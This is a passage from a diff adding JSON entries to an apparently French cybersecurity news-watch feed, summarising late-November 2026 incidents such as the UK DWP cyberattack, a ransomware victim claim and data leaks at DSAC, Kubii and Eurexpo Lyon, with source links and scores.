+        },
+        {
+          "title": "UK’s Biggest-Spending Government Department Confirms It Was Hit by a Cyberattack",
+          "cve": null,
+          "severity": "news",
+          "score": 68,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par SecurityWeek.\n\nThe United Kingdom's Department for Work and Pensions took its systems offline due to a deliberate cyberattack.\n\nThe United Kingdom’s Department for Work and Pensions took its systems offline due to a deliberate cyberattack.\n\nSubscribe to the SecurityWeek Email Briefing for the latest cybersecurity threats, trends, and expert insights.\n\nSubscribe to the SecurityWeek Email Briefing to stay informed on the latest threats, trends, and technology, along with i…",
+          "detail": "Incident de sécurité rapporté par SecurityWeek.\n\nThe United Kingdom's Department for Work and Pensions took its systems offline due to a deliberate cyberattack.\n\nThe United Kingdom’s Department for Work and Pensions took its systems offline due to a deliberate cyberattack.\n\nSubscribe to the SecurityWeek Email Briefing for the latest cybersecurity threats, trends, and expert insights.\n\nSubscribe to the SecurityWeek Email Briefing to stay informed on the latest threats, trends, and technology, along with insightful columns from industry experts.\n\nSecurityWeek’s Cyber AI & Automation Summit pushes the boundaries of security discussions by exploring the implications and applications of predictive AI, machine learning, and automation in modern cybersecurity programs.\n\nJoin to learn the four levels of architecting security into the agentic SDLC – from securing the code your developers' agents write to running a coordinated system of security agents you've built yourself.\n\nJensen Huang has been reinstated as President and CEO at NVIDIA.",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.securityweek.com/wp-content/uploads/2025/06/UK_Cyberwarfare.jpg",
+          "sources": [
+            {
+              "url": "https://www.securityweek.com/uks-biggest-spending-government-department-confirms-it-was-hit-by-a-cyberattack/",
+              "label": "SecurityWeek"
+            }
+          ],
+          "url": "https://www.securityweek.com/uks-biggest-spending-government-department-confirms-it-was-hit-by-a-cyberattack/",
+          "pubDate": "2026-11-30T08:22:53.000Z"
+        },
+        {
+          "title": "Burns White — rançongiciel SilentRansomGroup",
+          "cve": null,
+          "severity": "news",
+          "score": 66,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Incident de sécurité rapporté par ransomware.live.\n\nVictime revendiquée par le groupe de rançongiciel SilentRansomGroup. Secteur : Professional Services. Burns White LLC is a full-service law firm based in the United States, headquartered in Pittsburgh, Pennsylvania. It provides legal services across practice areas including litigation, insurance defense, corporate law, healthcare law, labor and employment, and professional liability.",
+          "detail": "Incident de sécurité rapporté par ransomware.live.\n\nVictime revendiquée par le groupe de rançongiciel SilentRansomGroup.\n\nSecteur : Professional Services.\n\nBurns White LLC is a full-service law firm based in the United States, headquartered in Pittsburgh, Pennsylvania. It provides legal services across practice areas including litigation, insurance defense, corporate law, healthcare law, labor and employment, and professional liability. The firm operates multiple offices throughout the northeastern and mid-Atlantic United States, serving corporate clients, insurers, and institutions. Industry: legal services.",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://images.ransomware.live/ransomware.png",
+          "sources": [
+            {
+              "url": "https://www.ransomware.live/id/QnVybnMgV2hpdGVAU2lsZW50UmFuc29tR3JvdXA=",
+              "label": "ransomware.live"
+            }
+          ],
+          "url": "https://www.ransomware.live/id/QnVybnMgV2hpdGVAU2lsZW50UmFuc29tR3JvdXA=",
+          "pubDate": "2026-11-30T22:27:47.683Z"
+        },
+        {
+          "title": "Cyberattaque à la DSAC, fuite de données de paiement",
+          "cve": null,
+          "severity": "news",
+          "score": 64,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Zataz.\n\nCyberattaque du portail DSAC en novembre 2026. Des données d’usagers, de commandes et de cartes partielles ont fuité.\n\nUn usager pouvait être touché même s’il avait payé sa redevance sans créer de compte. Pour les achats effectués sur la plateforme, la notification mentionne les noms, prénoms, adresses électroniques, dates de naissance et adresses IP utilisées au moment de la commande.",
+          "detail": "Incident de sécurité rapporté par Zataz.\n\nCyberattaque du portail DSAC en novembre 2026. Des données d’usagers, de commandes et de cartes partielles ont fuité.\n\nUn usager pouvait être touché même s’il avait payé sa redevance sans créer de compte. Pour les achats effectués sur la plateforme, la notification mentionne les noms, prénoms, adresses électroniques, dates de naissance et adresses IP utilisées au moment de la commande. Elle inclut aussi les coordonnées de commande, son numéro, sa date, son montant et son contenu. Ces éléments peuvent rattacher une opération précise à une personne identifiée.\n\nPour les titulaires de compte, la liste comprend la civilité, le nom, les prénoms, la date de naissance, le genre, l’adresse postale, les numéros de téléphone fixe et mobile ainsi que le numéro de fax. Elle inclut aussi l’entreprise, le numéro de TVA, la date de création du compte et les mots de passe, que le courriel présente comme chiffrés. La notification indique que la clé de chiffrement a été renouvelée. Elle invite les usagers à modifier leur mot de passe sur le portail.\n\nSelon la DSAC, le sous-traitant de la Direction générale de l’aviation civile (DGAC) a éteint ses serveurs dès qu’il a eu connaissance de l’attaque. Des mesures ont ensuite été prises pour sécuriser la réouverture du portail et un audit du code a été lancé. Le courriel ne précise ni le point d’entrée utilisé ni les conclusions de cet audit.\n\nLe courriel cite le type de carte, le nom du titulaire, la date d’expiration, un numéro de carte partiel et le cryptogramme. Il mentionne également l’identifiant de transaction SystèmPay ainsi qu’un résultat lié au contrôle de sécurité du paiement. La présence du cryptogramme dans cette liste est l’un des points que la notification laisse inexpliqués. Le document",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.zataz.com/wp-content/uploads/dsac_leak.jpg",
+          "sources": [
+            {
+              "url": "https://www.zataz.com/cyberattaque-a-la-dsac-fuite-de-donnees-de-paiement/",
+              "label": "Zataz"
+            }
+          ],
+          "url": "https://www.zataz.com/cyberattaque-a-la-dsac-fuite-de-donnees-de-paiement/",
+          "pubDate": "2026-11-30T18:20:08.000Z"
+        },
+        {
+          "title": "Alabama, le portail des retraites coupé par précaution",
+          "cve": null,
+          "severity": "news",
+          "score": 63,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Zataz.\n\nAprès une tentative de cyberattaque, le régime de retraite suspend son portail et alerte ses affiliés.\n\nFont Resizer Aa Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites Actus cyber Justice Sécurité réseaux sociaux Vie privée OSINT News Darkweb Fuite de données Codes malveillants Espionnage Sécurité Ransomwares Piratage / Hack infiltration Intelligence Artificielle ZATAZ Community Userlock Communi…",
+          "detail": "Incident de sécurité rapporté par Zataz.\n\nAprès une tentative de cyberattaque, le régime de retraite suspend son portail et alerte ses affiliés.\n\nFont Resizer Aa Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites Actus cyber Justice Sécurité réseaux sociaux Vie privée OSINT News Darkweb Fuite de données Codes malveillants Espionnage Sécurité Ransomwares Piratage / Hack infiltration Intelligence Artificielle ZATAZ Community Userlock Community Réseaux sociaux ZATAZ News Letter ZATAZ – Chaque vendredi midi PROTOCOLE D&rsquo;ALERTE ZATAZ Logiciels Vidéos Vidéos Youtube ZATAZ Émission ZATAZ sur Twitch Moteurs de recherche de fuites Follow US Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites ZATAZ.COM > Actualités > Actualités > cyber actualité > Alabama, le portail des retraites coupé par précaution Actualités cyber actualité Divers éducation cybersécurité Santé & Medecine Alabama, le portail des retraites coupé par précaution dernière mise à jour : 30/11/2026 20:00 Par Damien Bancal - Chercheur / Journaliste / Conférencier / Enseignant Il y a 11 heures Il y a 11 heures Partager 4 minutes de lecture Partager Après une tentative de cyberattaque signalée le 30 novembre, l’organisme de retraite de l’Alabama a suspendu l’accès à son portail et mis ses affiliés en garde contre les courriels suspects. Les Retirement Systems of Alabama (RSA) ont détecté une tentative de cyberattaque tôt le lundi 30 novembre 2026. L’organisme a mis hors ligne son portail Member Online Services (MOS) par précaution, le temps de prendre des mesures pour protéger ses systèmes et les informations de ses affiliés. Cet espace permet de consulter un dossier de retraite et de gérer certaine",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.zataz.com/wp-content/uploads/retraite_leak.jpg",
+          "sources": [
+            {
+              "url": "https://www.zataz.com/alabama-le-portail-des-retraites-coupe-par-precaution/",
+              "label": "Zataz"
+            }
+          ],
+          "url": "https://www.zataz.com/alabama-le-portail-des-retraites-coupe-par-precaution/",
+          "pubDate": "2026-11-30T18:00:12.000Z"
+        },
+        {
+          "title": "Grenoble : un accès à un pare-feu Fortinet mis en vente",
+          "cve": null,
+          "severity": "news",
+          "score": 59,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Zataz.\n\nUn pirate informatique vend des accès Fortinet et revendique plusieurs intrusions, dont deux entreprises françaises.\n\nFont Resizer Aa Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites Actus cyber Justice Sécurité réseaux sociaux Vie privée OSINT News Darkweb Fuite de données Codes malveillants Espionnage Sécurité Ransomwares Piratage / Hack infiltration Intelligence Artificielle ZATAZ Community Us…",
+          "detail": "Incident de sécurité rapporté par Zataz.\n\nUn pirate informatique vend des accès Fortinet et revendique plusieurs intrusions, dont deux entreprises françaises.\n\nFont Resizer Aa Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites Actus cyber Justice Sécurité réseaux sociaux Vie privée OSINT News Darkweb Fuite de données Codes malveillants Espionnage Sécurité Ransomwares Piratage / Hack infiltration Intelligence Artificielle ZATAZ Community Userlock Community Réseaux sociaux ZATAZ News Letter ZATAZ – Chaque vendredi midi PROTOCOLE D&rsquo;ALERTE ZATAZ Logiciels Vidéos Vidéos Youtube ZATAZ Émission ZATAZ sur Twitch Moteurs de recherche de fuites Follow US Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites ZATAZ.COM > Actualités > Actualités > cyber actualité > Grenoble : un accès à un pare-feu Fortinet mis en vente cyber actualité Divers éducation cybersécurité Piratage Social Engineering (SE) Grenoble : un accès à un pare-feu Fortinet mis en vente dernière mise à jour : 30/11/2026 21:54 Par Damien Bancal - Chercheur / Journaliste / Conférencier / Enseignant Il y a 9 heures Il y a 9 heures Partager 9 minutes de lecture Partager Un cybercriminel affirme détenir les accès administrateur au pare-feu d’une entreprise française spécialisée dans l’assurance. Une porte d’entrée particulièrement sensible, proposée à 9 500 dollars. Un pirate informatique repéré par ZATAZ propose, depuis le 30 novembre 2026, un accès privilégié au réseau informatique d’une entreprise française implantée à Grenoble. Active dans les secteurs de l’assurance, de l’évaluation des risques et des services financiers, cette société disposerait d’une infrastructure comprenant 58 équipements inf",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.zataz.com/wp-content/uploads/tableau_pirate_1ucifer_titre.jpg",
+          "sources": [
+            {
+              "url": "https://www.zataz.com/grenoble-un-acces-a-un-pare-feu-fortinet-mis-en-vente/",
+              "label": "Zataz"
+            }
+          ],
+          "url": "https://www.zataz.com/grenoble-un-acces-a-un-pare-feu-fortinet-mis-en-vente/",
+          "pubDate": "2026-11-30T19:43:35.000Z"
+        },
+        {
+          "title": "Cyberattaque en Tchéquie : trois services publics suspendus",
+          "cve": null,
+          "severity": "news",
+          "score": 59,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Zataz.\n\nCyberattaque : trois services publics suspendus et une mystérieuse revendication signée Gothic Panda.\n\nFont Resizer Aa Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites Actus cyber Justice Sécurité réseaux sociaux Vie privée OSINT News Darkweb Fuite de données Codes malveillants Espionnage Sécurité Ransomwares Piratage / Hack infiltration Intelligence Artificielle ZATAZ Community Userlock Communit…",
+          "detail": "Incident de sécurité rapporté par Zataz.\n\nCyberattaque : trois services publics suspendus et une mystérieuse revendication signée Gothic Panda.\n\nFont Resizer Aa Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites Actus cyber Justice Sécurité réseaux sociaux Vie privée OSINT News Darkweb Fuite de données Codes malveillants Espionnage Sécurité Ransomwares Piratage / Hack infiltration Intelligence Artificielle ZATAZ Community Userlock Community Réseaux sociaux ZATAZ News Letter ZATAZ – Chaque vendredi midi PROTOCOLE D&rsquo;ALERTE ZATAZ Logiciels Vidéos Vidéos Youtube ZATAZ Émission ZATAZ sur Twitch Moteurs de recherche de fuites Follow US Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites ZATAZ.COM > Actualités > Actualités > cyber actualité > Cyberattaque en Tchéquie : trois services publics suspendus Actualités cyber actualité Divers éducation cybersécurité Internet Clandestin (darknet) Piratage Cyberattaque en Tchéquie : trois services publics suspendus dernière mise à jour : 30/11/2026 21:23 Par Damien Bancal - Chercheur / Journaliste / Conférencier / Enseignant Il y a 10 heures Il y a 10 heures Partager 6 minutes de lecture Partager Une tentative de cyberattaque contre le portail citoyen tchèque a entraîné la suspension de trois services gouvernementaux numériques. Une mystérieuse signature revendique cette opération informatique. Les autorités tchèques ont temporairement désactivé trois plateformes numériques gouvernementales après la détection d’une tentative de cyberattaque, le 29 novembre 2026. Le portail citoyen, le portail de l’administration publique et l’application d’identification numérique eDoklady sont concernés. Les premières investigation",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.zataz.com/wp-content/uploads/bandit_panda_titre.jpg",
+          "sources": [
+            {
+              "url": "https://www.zataz.com/cyberattaque-en-tchequie-trois-services-publics-suspendus/",
+              "label": "Zataz"
+            }
+          ],
+          "url": "https://www.zataz.com/cyberattaque-en-tchequie-trois-services-publics-suspendus/",
+          "pubDate": "2026-11-30T19:07:09.000Z"
+        },
+        {
+          "title": "Identité numérique : l’atelier ZATAZ avec 3 600 élèves",
+          "cve": null,
+          "severity": "news",
+          "score": 59,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Zataz.\n\nUn cadeau dans un jeu vidéo, une vidéo virale, un compte piraté. Avec plus de 3 600 élèves, ZATAZ a travaillé sur les décisions qui changent la suite. Du 14 septembre au 27 novembre 2026, j’ai renc…\n\nFont Resizer Aa Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites Actus cyber Justice Sécurité réseaux sociaux Vie privée OSINT News Darkweb Fuite de données Codes malveillants Espionnage Sécurité Ran…",
+          "detail": "Incident de sécurité rapporté par Zataz.\n\nUn cadeau dans un jeu vidéo, une vidéo virale, un compte piraté. Avec plus de 3 600 élèves, ZATAZ a travaillé sur les décisions qui changent la suite. Du 14 septembre au 27 novembre 2026, j’ai renc…\n\nFont Resizer Aa Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites Actus cyber Justice Sécurité réseaux sociaux Vie privée OSINT News Darkweb Fuite de données Codes malveillants Espionnage Sécurité Ransomwares Piratage / Hack infiltration Intelligence Artificielle ZATAZ Community Userlock Community Réseaux sociaux ZATAZ News Letter ZATAZ – Chaque vendredi midi PROTOCOLE D&rsquo;ALERTE ZATAZ Logiciels Vidéos Vidéos Youtube ZATAZ Émission ZATAZ sur Twitch Moteurs de recherche de fuites Follow US Actus cyber Darkweb Intelligence Artificielle ZATAZ Community Logiciels Vidéos Moteurs de recherche de fuites ZATAZ.COM > Actualités > Actualités > AI > Identité numérique : l’atelier ZATAZ avec 3 600 élèves Actualités AI cyber actualité Divers éducation cybersécurité Identité numérique : l’atelier ZATAZ avec 3 600 élèves dernière mise à jour : 30/11/2026 19:40 Par Damien Bancal - Chercheur / Journaliste / Conférencier / Enseignant Il y a 11 heures Il y a 11 heures Partager 7 minutes de lecture Partager Un cadeau dans un jeu vidéo, une vidéo virale, un compte piraté. Avec plus de 3 600 élèves, ZATAZ a travaillé sur les décisions qui changent la suite. Du 14 septembre au 27 novembre 2026, j’ai rencontré un peu plus de 3 600 élèves de 11 à 17 ans dans plusieurs dizaines de collèges et lycées en France. Pendant ces trois mois, 342 élèves ont répondu aux questionnaires , avec une répartition de 50 % de filles et 50 % de garçons . L’atelier « IRL. Qui es-tu ? » part de leurs usages des jeux",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.zataz.com/wp-content/uploads/id_ecole_2026.jpg",
+          "sources": [
+            {
+              "url": "https://www.zataz.com/identite-numerique-latelier-zataz-avec-3-600-eleves/",
+              "label": "Zataz"
+            }
+          ],
+          "url": "https://www.zataz.com/identite-numerique-latelier-zataz-avec-3-600-eleves/",
+          "pubDate": "2026-11-30T17:39:36.000Z"
+        },
+        {
+          "title": "Kubii : un pirate accède aux données clients du spécialiste français du Raspberry Pi",
+          "cve": null,
+          "severity": "news",
+          "score": 52,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Cyberattaque.org.\n\nKubii, spécialiste français de la vente de Raspberry Pi et de matériel électronique, confirme avoir été victime d'une cyberattaque. Dans un email dont\n\nAttaque Mis à jour le 30 novembre 2026 à 20h44 Kubii : un pirate accède aux données clients du spécialiste français du Raspberry Pi Kubii, spécialiste français de la vente de Raspberry Pi et de matériel électronique, confirme avoir été victime d&rsquo;une cyberattaque.",
+          "detail": "Incident de sécurité rapporté par Cyberattaque.org.\n\nKubii, spécialiste français de la vente de Raspberry Pi et de matériel électronique, confirme avoir été victime d'une cyberattaque. Dans un email dont\n\nAttaque Mis à jour le 30 novembre 2026 à 20h44 Kubii : un pirate accède aux données clients du spécialiste français du Raspberry Pi Kubii, spécialiste français de la vente de Raspberry Pi et de matériel électronique, confirme avoir été victime d&rsquo;une cyberattaque. Dans un email dont Cyberattaque.org s&rsquo;est procuré une copie, l&rsquo;entreprise reconnaît un accès non autorisé à ses systèmes et une exposition potentielle des données de ses clients. Noms, adresses, dates de naissance, historiques de commandes, factures et mots de passe chiffrés figurent parmi les informations concernées. Kubii révèle également avoir supprimé un code malveillant et corrigé une faille de sécurité exploitée par l&rsquo;attaquant. L&rsquo;entreprise poursuit ses investigations pour déterminer si les données ont effectivement été consultées ou copiées.\n\nFondée en 2011 et basée à Dardilly, près de Lyon, Kubii est une entreprise française spécialisée dans la distribution de matériel informatique et électronique. Revendeur officiel de Raspberry Pi, Arduino et micro:bit, elle s&rsquo;adresse aux particuliers, aux passionnés de programmation, aux établissements scolaires et aux professionnels. Sa boutique en ligne commercialise notamment des nano-ordinateurs, des composants électroniques et des équipements de robotique et de domotique.\n\nDans sa notification, Kubii explique que des personnes non autorisées ont eu accès à des données liées aux achats réalisés sur sa boutique en ligne. L&rsquo;entreprise identifie plusieurs catégories d&rsquo;informations susceptibles d&rsquo;être concernées",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.cyberattaque.org/wp-content/uploads/2026/11/kubii-cyberattaque.jpg",
+          "sources": [
+            {
+              "url": "https://www.cyberattaque.org/kubii-un-pirate-accede-aux-donnees-clients-du-specialiste-francais-du-raspberry-pi/",
+              "label": "Cyberattaque.org"
+            }
+          ],
+          "url": "https://www.cyberattaque.org/kubii-un-pirate-accede-aux-donnees-clients-du-specialiste-francais-du-raspberry-pi/",
+          "pubDate": "2026-11-30T19:43:49.000Z"
+        },
+        {
+          "title": "Courir, Adidas, H&M, Primark, Aldi : les cartes cadeaux perturbées en pleine vague de cyberattaques",
+          "cve": null,
+          "severity": "news",
+          "score": 52,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Cyberattaque.org.\n\nLa vague de cyberattaques visant le secteur des cartes cadeaux semble loin d'être terminée. Depuis le dimanche 29 novembre 2026, plusieurs opérateurs ont\n\nAttaque Mis à jour le 30 novembre 2026 à 20h15 Courir, Adidas, H&M, Primark, Aldi : les cartes cadeaux perturbées en pleine vague de cyberattaques La vague de cyberattaques visant le secteur des cartes cadeaux semble loin d&rsquo;être terminée.",
+          "detail": "Incident de sécurité rapporté par Cyberattaque.org.\n\nLa vague de cyberattaques visant le secteur des cartes cadeaux semble loin d'être terminée. Depuis le dimanche 29 novembre 2026, plusieurs opérateurs ont\n\nAttaque Mis à jour le 30 novembre 2026 à 20h15 Courir, Adidas, H&M, Primark, Aldi : les cartes cadeaux perturbées en pleine vague de cyberattaques La vague de cyberattaques visant le secteur des cartes cadeaux semble loin d&rsquo;être terminée. Depuis le dimanche 29 novembre 2026, plusieurs opérateurs ont suspendu une partie de leurs services, affectant les cartes cadeaux de nombreuses enseignes, parmi lesquelles Courir, Adidas, H&M, Primark ou encore Aldi. Ces nouvelles perturbations interviennent alors que plusieurs géants du secteur reconnaissent faire face à des tentatives de fraude automatisées d&rsquo;une ampleur exceptionnelle.\n\nDimanche soir, les cartes cadeaux dématérialisées de Courir, l&rsquo;une des principales enseignes françaises spécialisées dans la vente de sneakers, deviennent inutilisables sur son site marchand, selon un témoignage transmis à Cyberattaque.org.\n\nNotre source explique qu&rsquo;il était encore possible de générer de nouvelles cartes cadeaux jusqu&rsquo;à dimanche soir, mais que leur utilisation pour régler une commande en ligne était devenue impossible. En contactant le service après-vente de l&rsquo;enseigne, un interlocuteur lui aurait indiqué oralement qu&rsquo;une attaque était à l&rsquo;origine de ces difficultés.\n\nLes problèmes rencontrés par notre source ne semblent pas isolés. Dès le samedi 28 novembre, une cliente de Courir expliquait également sur Trustpilot que sa carte cadeau n&rsquo;avait pas fonctionné lors de sa commande, laquelle avait malgré tout été validée.\n\nÀ ce jour, aucune communication officielle de Courir confi",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.cyberattaque.org/wp-content/uploads/2026/11/carte-cadeau-courir.jpg",
+          "sources": [
+            {
+              "url": "https://www.cyberattaque.org/courir-adidas-hm-primark-aldi-les-cartes-cadeaux-perturbees-en-pleine-vague-de-cyberattaques/",
+              "label": "Cyberattaque.org"
+            }
+          ],
+          "url": "https://www.cyberattaque.org/courir-adidas-hm-primark-aldi-les-cartes-cadeaux-perturbees-en-pleine-vague-de-cyberattaques/",
+          "pubDate": "2026-11-30T19:15:09.000Z"
+        },
+        {
+          "title": "Eurexpo Lyon : une cyberattaque expose des mots de passe et des plaques d’immatriculation",
+          "cve": null,
+          "severity": "news",
+          "score": 52,
+          "corroboration": 2,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Cyberattaque.org.\n\nEurexpo Lyon, l'un des plus grands parcs d'expositions de France, confirme une cyberattaque ayant entraîné le vol de données personnelles de ses clients.\n\nAttaque Mis à jour le 30 novembre 2026 à 15h36 Eurexpo Lyon : une cyberattaque expose des mots de passe et des plaques d’immatriculation Eurexpo Lyon, l&rsquo;un des plus grands parcs d&rsquo;expositions de France, confirme une cyberattaque ayant entraîné le vol de données personnelles de ses clients.",
+          "detail": "Incident de sécurité rapporté par Cyberattaque.org.\n\nEurexpo Lyon, l'un des plus grands parcs d'expositions de France, confirme une cyberattaque ayant entraîné le vol de données personnelles de ses clients.\n\nAttaque Mis à jour le 30 novembre 2026 à 15h36 Eurexpo Lyon : une cyberattaque expose des mots de passe et des plaques d’immatriculation Eurexpo Lyon, l&rsquo;un des plus grands parcs d&rsquo;expositions de France, confirme une cyberattaque ayant entraîné le vol de données personnelles de ses clients. Dans un email dont Cyberattaque.org s&rsquo;est procuré une copie, l&rsquo;établissement révèle qu&rsquo;un pirate a exploité une faille de sécurité chez un prestataire de billetterie et de gestion des accès. Noms, adresses email, entreprises, mots de passe en clair et numéros de plaques d&rsquo;immatriculation figurent parmi les informations dérobées. L&rsquo;incident, découvert le 26 novembre 2026, a été déclaré à la CNIL et a fait l&rsquo;objet d&rsquo;une plainte. Nos recherches révèlent par ailleurs des similitudes particulièrement troublantes avec plusieurs cyberattaques visant d&rsquo;autres parcs d&rsquo;expositions européens.\n\nSitué à Chassieu, dans la métropole de Lyon, Eurexpo est un parc d&rsquo;expositions exploité par le groupe GL events. Avec 150 000 m² de surface, sept halls et environ 13 000 places de stationnement, il accueille de grands événements professionnels et grand public, parmi lesquels le Sirha Lyon, Equita Lyon, la Foire de Lyon et le Salon automobile de Lyon. Ses infrastructures accueillent chaque année des visiteurs, exposants, organisateurs et prestataires.\n\nSelon la notification adressée aux clients, Eurexpo Lyon a pris connaissance de l&rsquo;incident le 26 novembre 2026. Un cybercriminel a exploité une vulnérabilité dans l&rsquo;applic",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.cyberattaque.org/wp-content/uploads/2026/11/IMG_4320.jpeg",
+          "sources": [
+            {
+              "url": "https://www.cyberattaque.org/eurexpo-lyon-une-cyberattaque-expose-des-mots-de-passe-et-des-plaques-dimmatriculation/",
+              "label": "Cyberattaque.org"
+            },
+            {
+              "url": "https://www.it-connect.fr/pcloud-pass-cyberattaque-gestionnaire-mots-de-passe/",
+              "label": "IT-Connect"
+            }
+          ],
+          "url": "https://www.cyberattaque.org/eurexpo-lyon-une-cyberattaque-expose-des-mots-de-passe-et-des-plaques-dimmatriculation/",
+          "pubDate": "2026-11-30T14:36:19.000Z"
+        },
+        {
+          "title": "Bouygues Immobilier : des courriers de clients exposés après la cyberattaque de Maileva",
+          "cve": null,
+          "severity": "news",
+          "score": 52,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Cyberattaque.org.\n\nBouygues Immobilier confirme être touché par la cyberattaque de Maileva, filiale de Docaposte appartenant au groupe La Poste. Dans un communiqué publié le\n\nAttaque Mis à jour le 30 novembre 2026 à 13h05 Bouygues Immobilier : des courriers de clients exposés après la cyberattaque de Maileva Bouygues Immobilier confirme être touché par la cyberattaque de Maileva, filiale de Docaposte appartenant au groupe La Poste.",
+          "detail": "Incident de sécurité rapporté par Cyberattaque.org.\n\nBouygues Immobilier confirme être touché par la cyberattaque de Maileva, filiale de Docaposte appartenant au groupe La Poste. Dans un communiqué publié le\n\nAttaque Mis à jour le 30 novembre 2026 à 13h05 Bouygues Immobilier : des courriers de clients exposés après la cyberattaque de Maileva Bouygues Immobilier confirme être touché par la cyberattaque de Maileva, filiale de Docaposte appartenant au groupe La Poste. Dans un communiqué publié le 26 novembre 2026, le promoteur immobilier français reconnaît que des données personnelles liées à certains courriers adressés à ses clients ont été exposées. Noms, prénoms et adresses postales sont concernés, mais également des informations figurant à l&rsquo;intérieur des correspondances. Une situation particulièrement préoccupante dans le secteur immobilier, où les échanges peuvent porter sur des acquisitions de logements, des échéances de paiement et des opérations financières importantes.\n\nCe dernier point est essentiel : la fuite ne se limite pas aux coordonnées des destinataires. Comme nous l&rsquo;évoquions dans notre enquête sur les révélations exclusives du hacker présumé à l&rsquo;origine de la cyberattaque de Maileva , l&rsquo;individu revendiquant l&rsquo;intrusion affirme avoir récupéré des documents confidentiels appartenant à différentes entreprises. Si ses déclarations ne sont pas toutes vérifiées, Bouygues Immobilier confirme désormais officiellement que des informations contenues dans certains de ses courriers sont concernées.\n\nFiliale du groupe Bouygues, Bouygues Immobilier est l&rsquo;un des principaux promoteurs immobiliers français. L&rsquo;entreprise développe et commercialise notamment des logements neufs, des résidences et des programmes immobiliers destin",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.cyberattaque.org/wp-content/uploads/2026/11/IMG_4316.jpeg",
+          "sources": [
+            {
+              "url": "https://www.cyberattaque.org/bouygues-immobilier-des-courriers-de-clients-exposes-apres-la-cyberattaque-de-maileva/",
+              "label": "Cyberattaque.org"
+            }
+          ],
+          "url": "https://www.cyberattaque.org/bouygues-immobilier-des-courriers-de-clients-exposes-apres-la-cyberattaque-de-maileva/",
+          "pubDate": "2026-11-30T12:05:32.000Z"
+        },
+        {
+          "title": "Une IA aurait réussi à casser le chiffrement RSA : 21 des plus grands cryptographes mondiaux se mobilisent",
+          "cve": null,
+          "severity": "news",
+          "score": 52,
+          "corroboration": 1,
+          "region": "fr",
+          "body": "Incident de sécurité rapporté par Cyberattaque.org.\n\nUne intelligence artificielle aurait-elle réussi à mettre à mal l&#8217;un des principaux piliers de la sécurité informatique mondiale... L’article Une IA aurait réussi à casser le chiffrement RSA : 21 des plus grands cryptographes mondiaux se mobilisent est apparu en premier sur Cyberattaque.org .",
+          "detail": "Incident de sécurité rapporté par Cyberattaque.org.\n\nUne intelligence artificielle aurait-elle réussi à mettre à mal l&#8217;un des principaux piliers de la sécurité informatique mondiale... L’article Une IA aurait réussi à casser le chiffrement RSA : 21 des plus grands cryptographes mondiaux se mobilisent est apparu en premier sur Cyberattaque.org .",
+          "action": "Surveiller les indicateurs de compromission associés et contrôler les actifs exposés.",
+          "image": "https://www.cyberattaque.org/wp-content/uploads/2026/11/IMG_4309.jpeg",
+          "sources": [
+            {
+              "url": "https://www.cyberattaque.org/ia-cryptographe-cybersecurite/",
+              "label": "Cyberattaque.org"
+            }
+          ],
+          "url": "https://www.cyberattaque.org/ia-cryptographe-cybersecurite/",
+          "pubDate": "2026-11-30T05:58:23.000Z"
+        }
+      ]
+    },
+    {
+      "id": "culture",
+      "items": [
+        {
+          "title": "The Evolution of CyberAv3ngers Water and Wastewater Systems Targeting",
+          "cve": null,
+          "severity": "culture",
+          "score": 89,
+          "corroboration": 1,
+          "region": "intl",
+          "body": "Signal de veille — Unit 42.\n\nWe identified and analyzed a campaign by a threat actor group targeting internet-exposed industrial control systems (ICS).\n\nWe identified and analyzed a sustained campaign by a group we have identified as TGR-STA-1128 (aka CyberAv3ngers, Storm-0784). This group targeted internet-exposed industrial control systems (ICS) for water, wastewater and energy organizations in the U.S.",
